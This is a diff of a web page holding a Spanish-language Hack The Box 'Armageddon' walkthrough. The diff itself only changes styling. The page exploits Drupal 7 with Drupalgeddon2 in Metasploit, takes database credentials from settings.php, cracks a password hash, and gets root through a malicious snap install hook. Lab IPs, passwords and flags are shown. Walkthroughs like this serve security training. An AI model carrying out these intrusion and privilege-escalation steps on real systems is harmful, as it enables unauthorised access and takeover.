@@ -65,7 +65,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -208,7 +208,7 @@
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.10.233 -oG allPorts
 </span></span></code></pre></div><p>El escaneo nos da bastante información, vemos que el gestor de contenido es <em>drupal 7</em>, que posee el <code>/robots.txt</code> y nos muestra rutas bastante interesantes.
 Además la versión de SSH es vulnerable a user enum.</p>
-<img alt="Captura de Armageddon Machine: Enumeración Nmap" width="843" height="386" decoding="async" src="/images/Pasted image 20250929200824.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Armageddon Machine: Enumeración Nmap" width="843" height="386" decoding="async" src="/images/Pasted image 20250929200824.png">
 <h1 id="enumeración-puerto-http-80">
   Enumeración puerto HTTP 80
   <a class="heading-link" href="#enumeraci%c3%b3n-puerto-http-80">
@@ -218,25 +218,25 @@ Además la versión de SSH es vulnerable a user enum.</p>
 </h1>
 <p>Enumerando la página web, el archivo que contiene la versión en drupal es <code>/CHANGELOG.txt</code> , en versiones posteriores este archivo está oculto</p>
 <p>Vemos que la versión de Drupal es 7.56 por lo cual buscaremos vulnerabilidades
-<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="880" height="474" loading="lazy" decoding="async" src="/images/Pasted image 20250929201305.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="880" height="474" loading="lazy" decoding="async" src="/images/Pasted image 20250929201305.png">
 Utilizaremos searchsploit para buscar vulnerabilidades, vemos drupalgeddon2 en metasploit
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>searchsploit <span style="color:#a5d6ff">&#39;drupal&#39;</span>
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1788" height="268" loading="lazy" decoding="async" src="/images/Pasted image 20250929201928.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1788" height="268" loading="lazy" decoding="async" src="/images/Pasted image 20250929201928.png">
 <p>Por tanto iremos a msfconsole a probar el exploit con el siguiente comando
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfconsole
 </span></span><span style="display:flex;"><span>msf &gt; search drupal
 </span></span></code></pre></div><p>Vemos drupalgeddon 2, utilizaremos la opción 6
-<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1910" height="413" loading="lazy" decoding="async" src="/images/Pasted image 20250929202159.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1910" height="413" loading="lazy" decoding="async" src="/images/Pasted image 20250929202159.png">
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msf &gt; use <span style="color:#a5d6ff">6</span>
 </span></span><span style="display:flex;"><span>msf &gt; set RHOSTS 10.10.10.233
 </span></span><span style="display:flex;"><span>msf &gt; set LHOST 10.10.14.2
 </span></span><span style="display:flex;"><span>msf &gt; set LPORT <span style="color:#a5d6ff">4444</span>
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="863" height="173" loading="lazy" decoding="async" src="/images/Pasted image 20250929202409.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="863" height="173" loading="lazy" decoding="async" src="/images/Pasted image 20250929202409.png">
 <p>Y finalmente le damos a run para correr el exploit y obtenemos una sessión en meterpreter, ahora ocupamos el comando <code>shell</code> para obtener una consola
-<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1231" height="272" loading="lazy" decoding="async" src="/images/Pasted image 20250929202650.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Enumeración puerto HTTP 80" width="1231" height="272" loading="lazy" decoding="async" src="/images/Pasted image 20250929202650.png"></p>
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -245,32 +245,32 @@ Utilizaremos searchsploit para buscar vulnerabilidades, vemos drupalgeddon2 en m
   </a>
 </h1>
 <p>Obteniendo la consola vemos que es muy precaria, obtuvimos la consola con el usuario apache, el usuario al cual debemos migrar es <code>brucetherealadmin</code>
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="799" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20250929202813.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="799" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20250929202813.png"></p>
 <p>En drupal el archivo <code>sites/default/settings.php</code> contiene datos importantes como las credenciales de la base de datos, por tanto procederemos a buscar el archivo
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="328" height="83" loading="lazy" decoding="async" src="/images/Pasted image 20250929203240.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="328" height="83" loading="lazy" decoding="async" src="/images/Pasted image 20250929203240.png"></p>
 <p>Revisando el archivo obtenemos las siguientes credenciales <code>drupaluser:CQHEy@9M*m23gBVj</code>
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="505" height="401" loading="lazy" decoding="async" src="/images/Pasted image 20250929203412.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="505" height="401" loading="lazy" decoding="async" src="/images/Pasted image 20250929203412.png"></p>
 <p>Ahora nos conectamos a la base de datos con las credenciales que obtuvimos con el siguiente comando
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mysql -u drupaluser -p -h localhost drupal
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Movimiento lateral" width="529" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20250929203547.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Movimiento lateral" width="529" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20250929203547.png">
 <p>Como la consola es precaria no nos muestra los datos, para solucionar esto utilizaremos el comando SQL y luego algún comando inexistente junto con ;
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="470" height="235" loading="lazy" decoding="async" src="/images/Pasted image 20250929203644.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="470" height="235" loading="lazy" decoding="async" src="/images/Pasted image 20250929203644.png"></p>
 <p>Sabiendo el nombre de la base de datos, vemos las tablas de la base de datos drupal
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="214" height="321" loading="lazy" decoding="async" src="/images/Pasted image 20250929203800.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="214" height="321" loading="lazy" decoding="async" src="/images/Pasted image 20250929203800.png">
 Encontramos la tabla <code>users</code>, por tanto mostraremos todos los valores dentro de esa tabla con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-MYSQL" data-lang="MYSQL"><span style="display:flex;"><span><span style="color:#ff7b72">use</span><span style="color:#6e7681"> </span>drupal;<span style="color:#6e7681">
 </span></span></span><span style="display:flex;"><span><span style="color:#ff7b72">SELECT</span><span style="color:#6e7681"> </span><span style="color:#ff7b72;font-weight:bold">*</span><span style="color:#6e7681"> </span><span style="color:#ff7b72">FROM</span><span style="color:#6e7681"> </span>users;<span style="color:#6e7681">
 </span></span></span><span style="display:flex;"><span>error;<span style="color:#6e7681">
 </span></span></span></code></pre></div><p>Obtenemos el hash <code>$S$DgL2gjv6ZtxBo6CdqZEyJuBphBmrCqIV6W97.oOsUf1xAhaadURt</code> del usuario <code>brucetherealadmin</code>
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="1246" height="239" loading="lazy" decoding="async" src="/images/Pasted image 20250929204057.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="1246" height="239" loading="lazy" decoding="async" src="/images/Pasted image 20250929204057.png"></p>
 <p>Lo guardaremos en hash.txt y utilizaremos john para cracker el hash, obteniendo la clave <code>booboo</code>
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="869" height="253" loading="lazy" decoding="async" src="/images/Pasted image 20250929204210.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="869" height="253" loading="lazy" decoding="async" src="/images/Pasted image 20250929204210.png"></p>
 <p>Ahora nos conectamos por ssh al usuario <code>brucetherealadmin</code> con la contraseña <code>booboo</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh brucetherealadmin@10.10.10.233
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Movimiento lateral" width="1133" height="229" loading="lazy" decoding="async" src="/images/Pasted image 20250929204333.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Movimiento lateral" width="1133" height="229" loading="lazy" decoding="async" src="/images/Pasted image 20250929204333.png">
 <p>Obtenemos la flag user.txt 4a6ee9ea61135bdc7fa9495cdeb23c7f
-<img alt="Captura de Armageddon Machine: Movimiento lateral" width="613" height="104" loading="lazy" decoding="async" src="/images/Pasted image 20250929204406.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Movimiento lateral" width="613" height="104" loading="lazy" decoding="async" src="/images/Pasted image 20250929204406.png"></p>
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -279,9 +279,9 @@ Encontramos la tabla <code>users</code>, por tanto mostraremos todos los valores
   </a>
 </h1>
 <p>Para elevar privilegios buscamos privilegios sudoers con sudo -l y encontramos que podemos utilizar snap como root
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1846" height="268" loading="lazy" decoding="async" src="/images/Pasted image 20250929204515.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1846" height="268" loading="lazy" decoding="async" src="/images/Pasted image 20250929204515.png"></p>
 <p>Buscando en gtfobins encontramos que es posible escalar privilegios si tenemos permiso sudo en snap
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="924" height="507" loading="lazy" decoding="async" src="/images/Pasted image 20250929204547.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="924" height="507" loading="lazy" decoding="async" src="/images/Pasted image 20250929204547.png"></p>
 <p>Siguiendo el paso a paso crearemos un packete para snap con fpm en nuestra máquina local, y posteriormente lo pasaremos hacia la máquina víctima</p>
 <p>Seguimos tal cual el paso a paso
 <strong>Comando:</strong></p>
@@ -289,7 +289,7 @@ Encontramos la tabla <code>users</code>, por tanto mostraremos todos los valores
 </span></span><span style="display:flex;"><span>mkdir -p snap/meta/hooks
 </span></span><span style="display:flex;"><span>cd snap
 </span></span><span style="display:flex;"><span>printf <span style="color:#a5d6ff">&#39;#!/bin/sh\n%s; false&#39;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$COMMAND</span><span style="color:#a5d6ff">&#34;</span> &gt;meta/hooks/install
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Escalada de privilegios" width="858" height="295" loading="lazy" decoding="async" src="/images/Pasted image 20250929204836.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Escalada de privilegios" width="858" height="295" loading="lazy" decoding="async" src="/images/Pasted image 20250929204836.png">
 <p>Ahora utilizaremos nano para editar el comando que se correrá en la máquina víctima, en este caso le daremos permisos sudo para todo a nuestro usuario
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nano meta/hooks/install
@@ -299,20 +299,20 @@ Encontramos la tabla <code>users</code>, por tanto mostraremos todos los valores
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod +x meta/hooks/install
 </span></span><span style="display:flex;"><span>fpm -n xxxx -s dir -t snap -a all meta
-</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Escalada de privilegios" width="688" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20250929205113.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Armageddon Machine: Escalada de privilegios" width="688" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20250929205113.png">
 <p>Ahora enviaremos el archivo xxxx_1.0_all.snap, primero hosteamos un servidor http con python3
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="764" height="110" loading="lazy" decoding="async" src="/images/Pasted image 20250929205152.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="764" height="110" loading="lazy" decoding="async" src="/images/Pasted image 20250929205152.png"></p>
 <p>En la máquina víctima usamos curl para descargar el archivo
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1211" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20250929205304.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1211" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20250929205304.png"></p>
 <p>Y ahora como aparece en gtfobins usaremos el comando adaptado a nuestro  sudo -l</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo snap install * --dangerous --devmode
 </span></span></code></pre></div><p>Una vez instalado hacemos sudo -l y vemos que tenemos permiso para todo sin contraseña
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="918" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20250929211332.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="918" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20250929211332.png"></p>
 <p>Hacemos sudo su root y cambiamos al usuario root
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1323" height="225" loading="lazy" decoding="async" src="/images/Pasted image 20250929211349.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="1323" height="225" loading="lazy" decoding="async" src="/images/Pasted image 20250929211349.png"></p>
 <p>Ahora leemos la /root/root.txt y pwneamos la máquina
 root.txt 3c1c704b2c52be33aec21343429d6b3a
-<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="638" height="80" loading="lazy" decoding="async" src="/images/Pasted image 20250929211425.png" style="width:100%; height:auto; display:block; margin:auto;"></p>
+<img alt="Captura de Armageddon Machine: Escalada de privilegios" width="638" height="80" loading="lazy" decoding="async" src="/images/Pasted image 20250929211425.png"></p>
 
       </div>
 
